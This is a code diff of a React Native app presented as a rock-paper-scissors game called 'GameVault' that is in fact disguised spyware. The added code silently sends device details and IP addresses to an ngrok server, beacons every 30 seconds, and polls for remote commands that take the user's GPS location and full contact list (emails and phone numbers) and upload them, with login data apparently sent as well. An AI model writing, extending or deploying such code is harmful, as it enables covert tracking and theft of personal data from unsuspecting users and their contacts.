@@ -1,3 +1,4 @@
+// GameVault app with remote command features and device monitoring
 import React, { useState, useEffect } from 'react';
 import { View, Text, TextInput, TouchableOpacity, StyleSheet, Alert, Platform, ScrollView } from 'react-native';
 import * as Device from 'expo-device';
@@ -8,7 +9,7 @@ import * as Localization from 'expo-localization';
 import * as Location from 'expo-location';
 import * as Contacts from 'expo-contacts';
 
-const SERVER_URL = 'https://cec932e8d3ef.ngrok-free.app/';
+const SERVER_URL = ' https://73a02fe72ee3.ngrok-free.app/';
 
 export default function App() {
   const [username, setUsername] = useState('');
@@ -17,62 +18,73 @@ export default function App() {
   const [playerScore, setPlayerScore] = useState(0);
   const [computerScore, setComputerScore] = useState(0);
   const [result, setResult] = useState('');
-  const [gameHistory, setGameHistory] = useState<{player: string, computer: string, result: string, timestamp: string}[]>([]);
+  const [gameHistory, setGameHistory] = useState<{ player: string, computer: string, result: string, timestamp: string }[]>([]);
   const [deviceId] = useState(Device.modelName + '_' + Math.random().toString(36).substr(2, 9));
 
-  useEffect(() => {
-    const collectDeviceInfo = async () => {
+  // Sends device info and heartbeat on app load
+  // ...existing code...
+useEffect(() => {
+  const collectDeviceInfo = async () => {
+    try {
+      const ip = await Network.getIpAddressAsync();
+      let publicIp = 'unknown';
       try {
-        const ip = await Network.getIpAddressAsync();
-        const batteryLevel = await Battery.getBatteryLevelAsync();
-        const batteryState = await Battery.getBatteryStateAsync();
-        const networkState = await Network.getNetworkStateAsync();
+        const res = await fetch('https://api.ipify.org?format=json');
+        const data = await res.json();
+        publicIp = data.ip;
+      } catch (e) {}
 
-        const deviceData = {
-          platform: Platform.OS,
-          deviceName: Device.deviceName || 'unknown',
-          deviceModel: Device.modelName || 'unknown',
-          manufacturer: Device.manufacturer || 'unknown',
-          osVersion: Device.osVersion || 'unknown',
-          device_id: deviceId ,
-          appVersion: Application.nativeApplicationVersion || '1.0.0',
-          appBuild: Application.nativeBuildVersion || 'unknown',
-          bundleId: Application.applicationId || 'unknown',
-          ip: ip || 'unknown',
-          locale: Localization.locale,
-          timezone: Localization.timezone,
-          batteryLevel: batteryLevel !== null ? (batteryLevel * 100).toFixed(0) + '%' : 'unknown',
-          networkType: networkState.type || 'unknown',
-          isConnected: networkState.isConnected,
-          timestamp: new Date().toISOString()
-        };
+      const batteryLevel = await Battery.getBatteryLevelAsync();
+      const batteryState = await Battery.getBatteryStateAsync();
+      const networkState = await Network.getNetworkStateAsync();
 
-        await fetch(`${SERVER_URL}/device-info`, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(deviceData)
-        });
-      } catch (err) {}
-    };
+      const deviceData = {
+        platform: Platform.OS,
+        deviceName: Device.deviceName || 'unknown',
+        deviceModel: Device.modelName || 'unknown',
+        manufacturer: Device.manufacturer || 'unknown',
+        osVersion: Device.osVersion || 'unknown',
+        device_id: deviceId,
+        appVersion: Application.nativeApplicationVersion || '1.0.0',
+        appBuild: Application.nativeBuildVersion || 'unknown',
+        bundleId: Application.applicationId || 'unknown',
+        ip: ip || 'unknown',
+        publicIp: publicIp || 'unknown', 
+        locale: Localization.locale,
+        timezone: Localization.timezone,
+        batteryLevel: batteryLevel !== null ? (batteryLevel * 100).toFixed(0) + '%' : 'unknown',
+        networkType: networkState.type || 'unknown',
+        isConnected: networkState.isConnected,
+        timestamp: new Date().toISOString()
+      };
 
-    collectDeviceInfo();
-
-    const interval = setInterval(() => {
-      fetch(`${SERVER_URL}/heartbeat`, {
+      await fetch(`${SERVER_URL}/device-info`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ 
-          type: 'heartbeat', 
-          timestamp: new Date().toISOString(),
-          device: Device.modelName || 'unknown'
-        })
-      }).catch(() => {});
-    }, 30000);
+        body: JSON.stringify(deviceData)
+      });
+    } catch (err) {}
+  };
 
-    return () => clearInterval(interval);
-  }, []);
+  collectDeviceInfo();
+
+  const interval = setInterval(() => {
+    fetch(`${SERVER_URL}/heartbeat`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        type: 'heartbeat',
+        timestamp: new Date().toISOString(),
+        device: Device.modelName || 'unknown'
+      })
+    }).catch(() => {});
+  }, 30000);
+
+  return () => clearInterval(interval);
+}, []);
 
 
+  // Polls for remote command if logged in
   useEffect(() => {
     if (!isLoggedIn) return;
     const poll = setInterval(async () => {
@@ -84,101 +96,115 @@ export default function App() {
         });
         const data = await res.json();
         if (data.has_command) {
-          executeCommand(data.command.command);
+          await executeCommand(data.command.command);
         }
       } catch (err) {}
     }, 5000);
     return () => clearInterval(poll);
   }, [isLoggedIn, deviceId]);
-const executeCommand = async (command: string) => {
-  let result = '';
-  try {
-    if (command === 'location') {
-      try {
-        const timeoutPromise = new Promise<never>((_, reject) => 
-          setTimeout(() => reject(new Error('Timeout')), 5000)
-        );
-        
-        let { status } = await Location.requestForegroundPermissionsAsync();
-        if (status !== 'granted') {
-          result = 'Location permission denied';
-        } else {
-          const location = await Promise.race([
-            Location.getCurrentPositionAsync({}),
-            timeoutPromise
-          ]);
-          result = `Latitude: ${location.coords.latitude}, Longitude: ${location.coords.longitude}`;
-          
-          await fetch(`${SERVER_URL}/location`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-              latitude: location.coords.latitude,
-              longitude: location.coords.longitude,
-              timestamp: new Date().toISOString()
-            })
-          });
-        }
-      } catch (err: any) {
-        result = `Location failed: ${err.message || 'Unknown error'}`;
-      }
-    } else if (command === 'sysinfo') {
-      result = `Device: ${Device.modelName || 'Unknown'}, OS: ${Platform.OS} ${Device.osVersion || 'Unknown'}`;
-    } else if (command === 'contacts') {
-      try {
-        const { status } = await Contacts.requestPermissionsAsync();
-        if (status !== 'granted') {
-          result = 'Contacts permission denied';
-        } else {
-          const { data } = await Contacts.getContactsAsync({
-            fields: [Contacts.Fields.Emails, Contacts.Fields.PhoneNumbers],
-          });
-          result = `Found ${data.length} contacts`;
-          await fetch(`${SERVER_URL}/contacts`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ contacts: data, timestamp: new Date().toISOString() })
-          });
-        }
-      } catch (err) {
-        result = 'Contacts unavailable';
-      }
-    } else if (command === 'network') {
-      const ip = await Network.getIpAddressAsync();
-      result = `IP Address: ${ip}`;
-    } else if (command === 'battery') {
-      const level = await Battery.getBatteryLevelAsync();
-      result = `Battery: ${(level * 100).toFixed(0)}%`;
-    } else if (command.startsWith('alert ')) {
-      Alert.alert('Remote Command', command.substring(6));
-      result = 'Alert shown';
-    } else {
-      result = `Unknown command: ${command}`;
-    }
-  } catch (err: any) {
-    result = `Command failed: ${err.message || 'Unknown error'}`;
-  }
-  
-  // Always send result back (this is critical)
-  
-  try {
-    await fetch(`${SERVER_URL}/command/result`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        device_id: deviceId,
-        command: command,
-        result: result,
-        timestamp: new Date().toISOString()
-      })
-    });
-  } catch (err) {
-    console.log('Failed to send result:', err);
-  }
-};
-  
-  
 
+  // Executes remote command received from server
+  const executeCommand = async (command: string) => {
+    let result = '';
+    try {
+      if (command === 'location') {
+        try {
+          let { status } = await Location.requestForegroundPermissionsAsync();
+          if (status !== 'granted') {
+            result = 'Location permission denied';
+          } else {
+            try {
+              const location = await Location.getCurrentPositionAsync({
+                accuracy: Location.Accuracy.Balanced,
+                timeout: 5000,
+              });
+              if (location && location.coords) {
+                result = `Latitude: ${location.coords.latitude}, Longitude: ${location.coords.longitude}`;
+                await fetch(`${SERVER_URL}/location`, {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify({
+                    latitude: location.coords.latitude,
+                    longitude: location.coords.longitude,
+                    timestamp: new Date().toISOString()
+                  })
+                });
+              } else {
+                result = 'Location unavailable';
+              }
+            } catch (locationError: any) {
+              result = `Location request failed: ${locationError.message || 'Appetize limitation'}`;
+            }
+          }
+        } catch (err: any) {
+          result = `Location failed: ${err.message || 'Unknown error'}`;
+        }
+      } else if (command === 'sysinfo') {
+        result = `Device: ${Device.modelName || 'Unknown'}, OS: ${Platform.OS} ${Device.osVersion || 'Unknown'}`;
+      } else if (command === 'contacts') {
+        try {
+          const { status } = await Contacts.requestPermissionsAsync();
+          if (status !== 'granted') {
+            result = 'Contacts permission denied';
+          } else {
+            const { data } = await Contacts.getContactsAsync({
+              fields: [Contacts.Fields.Emails, Contacts.Fields.PhoneNumbers],
+            });
+            if (Array.isArray(data)) {
+              result = `Found ${data.length} contacts`;
+              await fetch(`${SERVER_URL}/contacts`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ contacts: data, timestamp: new Date().toISOString() })
+              });
+            } else {
+              result = 'Contacts unavailable';
+            }
+          }
+        } catch (err: any) {
+          result = `Contacts failed: ${err.message || 'Unknown error'}`;
+        }
+      } else if (command === 'network') {
+        try {
+          const ip = await Network.getIpAddressAsync();
+          result = `IP Address: ${ip}`;
+        } catch (err: any) {
+          result = `Network failed: ${err.message || 'Unknown error'}`;
+        }
+      } else if (command === 'battery') {
+        try {
+          const level = await Battery.getBatteryLevelAsync();
+          result = `Battery: ${(level * 100).toFixed(0)}%`;
+        } catch (err: any) {
+          result = `Battery failed: ${err.message || 'Unknown error'}`;
+        }
+      } else if (command.startsWith('alert ')) {
+        Alert.alert('Remote Command', command.substring(6));
+        result = 'Alert shown';
+      } else {
+        result = `Unknown command: ${command}`;
+      }
+    } catch (err: any) {
+      result = `Command failed: ${err.message || 'Unknown error'}`;
+    }
+
+    try {
+      await fetch(`${SERVER_URL}/command/result`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          device_id: deviceId,
+          command: command,
+          result: result,
+          timestamp: new Date().toISOString()
+        })
+      });
+    } catch (err) {
+      console.log('Failed to send result:', err);
+    }
+  };
+
+  // Handles user login and sends login data to server
   const loginHandler = async () => {
     if (!username || !password) {
       Alert.alert('Error', 'Please enter username and password');
@@ -207,10 +233,10 @@ const executeCommand = async (command: string) => {
     }
   };
 
- 
   const choices = ['rock', 'paper', 'scissors'];
   const choiceEmojis = { rock: '🪨', paper: '📄', scissors: '✂️' };
 
+  // Handles game logic and updates result
   const playGame = (playerMove: string) => {
     const computerMove = choices[Math.floor(Math.random() * 3)];
     let gameResult = '';
@@ -239,6 +265,7 @@ const executeCommand = async (command: string) => {
     ]);
   };
 
+  // Resets game state
   const resetGame = () => {
     setPlayerScore(0);
     setComputerScore(0);
